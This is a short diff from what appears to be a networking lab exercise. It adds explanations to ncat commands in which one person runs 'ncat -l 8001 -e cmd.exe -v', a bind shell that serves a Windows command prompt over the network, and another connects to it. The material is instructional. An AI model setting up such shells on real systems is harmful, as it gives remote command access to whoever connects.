@@ -19,7 +19,11 @@ Download nmap on your Windows 10 Virtual Machine:  https://nmap.org/dist/nmap-7.
 
 Person 1: ncat -l 8001 -e cmd.exe -v
 
+"using ncat to listen on port 8001 and executes cmd.exe, -v means verbose and will show more information than it normally would"
+
 Person 2: ncat X.X.X.X 8001
+
+"initiating a connection to the ip of the computer the listener was setup on, and is initiating this on port 8001"
 
 # Part 2:
 
